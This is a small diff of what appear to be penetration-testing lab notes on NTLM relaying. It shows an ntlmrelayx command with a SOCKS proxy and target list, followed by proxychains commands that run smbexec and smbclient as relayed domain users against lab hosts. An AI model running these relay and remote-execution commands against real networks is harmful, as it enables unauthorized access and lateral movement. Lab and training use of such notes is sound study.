@@ -458,7 +458,7 @@ sudo ntlmrelayx.py -tf relayTargets.txt -smb2support -socks
 relayTargets.txt:
 all://172.16.117.50
 all://172.16.117.60
-- help
+- socks
 socks4  127.0.0.1 1080
 for admin status: proxychains4 -q smbexec.py INLANEFREIGHT/PETER@172.16.117.50 -no-pass
 for non-admin status:  proxychains4 -q smbclient.py INLANEFREIGHT/RMONTY@172.16.117.50 -no-pass
